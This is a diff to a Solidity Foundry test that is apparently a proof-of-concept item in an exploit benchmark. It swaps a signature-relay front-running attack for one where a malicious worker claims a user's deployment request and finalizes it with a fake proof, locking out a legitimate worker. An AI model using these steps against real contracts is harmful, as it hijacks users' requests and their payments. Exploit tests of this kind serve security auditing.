@@ -4,82 +4,50 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L08_r1 is ExhibitHarness {
-    uint256 private constant VICTIM_PK = 0xA11CE;
-    uint256 private constant COST = 100 ether;
+    address internal constant LEGIT_WORKER = address(0xB0B);
+    address internal constant ATTACKER = address(0xBAD);
+    address internal constant USER = address(0xCAFE);
 
-    address private victim;
-    address private attacker;
-    address private honestWorker;
+    function _createRequest(bytes32 pid, string memory prop, string memory url) private returns (bytes32 req) {
+        vm.prank(USER);
+        req = blueprint.createProjectIDAndDeploymentRequest(pid, prop, url);
+    }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
+        _impact("cond_front_run", 1);
 
-        victim = vm.addr(VICTIM_PK);
-        attacker = address(0xBEEF);
-        honestWorker = address(0xC0FFEE);
+        bytes32 p1 = keccak256("project-1");
+        bytes32 p2 = keccak256("project-2");
+        bytes32 r1 = _createRequest(p1, "proposal-1", "url-1");
+        bytes32 r2 = _createRequest(p2, "proposal-2", "url-2");
 
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-
-        _configurePayment();
-
-        (bytes32 pBefore, bytes32 rBefore) = _createPublicRequest(bytes32(uint256(1)));
-        vm.prank(honestWorker);
+        // Before attack: a legitimate worker can claim a fresh request.
+        vm.startPrank(LEGIT_WORKER);
         bool okBefore = _probe(
-            "honestWorkerClaim",
+            "submitDeploymentRequest",
             address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (pBefore, rBefore))
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p1, r1)
         );
-        assertTrue(okBefore, "before probe failed");
+        vm.stopPrank();
+        assertTrue(okBefore, "legitimate claim before attack failed");
 
-        (bytes32 pAfter, bytes32 rAfter) = _relayAndClaimSignedRequest();
+        // Attack: malicious worker claims request 2 and finalizes it with garbage proof.
+        vm.startPrank(ATTACKER);
+        blueprint.submitDeploymentRequest(p2, r2);
+        blueprint.submitProofOfDeployment(p2, r2, "garbage-proof");
+        vm.stopPrank();
 
-        (, address boundWorker) = blueprint.requestDeploymentStatus(rAfter);
-        assertEq(boundWorker, attacker, "attacker was not bound as worker");
+        assertEq(blueprint.getDeploymentProof(r2), "garbage-proof", "garbage proof was not accepted");
 
-        vm.prank(honestWorker);
+        // After attack: legitimate worker cannot claim the fresh request 2.
+        vm.startPrank(LEGIT_WORKER);
         bool okAfter = _probe(
-            "honestWorkerClaim",
+            "submitDeploymentRequest",
             address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (pAfter, rAfter))
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p2, r2)
         );
-        assertFalse(okAfter, "honest worker could still claim attacked request");
-    }
-
-    function _configurePayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
-
-        mockToken.mint(victim, COST * 10);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createPublicRequest(bytes32 pid) private returns (bytes32, bytes32) {
-        vm.prank(victim);
-        bytes32 rid = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "serverURL");
-        return (pid, rid);
-    }
-
-    function _relayAndClaimSignedRequest() private returns (bytes32, bytes32) {
-        bytes32 pid = bytes32(uint256(2));
-        string memory proposal = "base64Proposal2";
-        string memory server = "serverURL";
-
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, server);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(VICTIM_PK, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-
-        vm.prank(attacker);
-        bytes32 rid = blueprint.createAgentWithTokenWithSig(
-            pid, proposal, address(0), server, address(mockToken), sig
-        );
-
-        vm.prank(attacker);
-        blueprint.submitDeploymentRequest(pid, rid);
-
-        return (pid, rid);
+        vm.stopPrank();
+        assertFalse(okAfter, "legitimate claim after attack should revert");
     }
 }
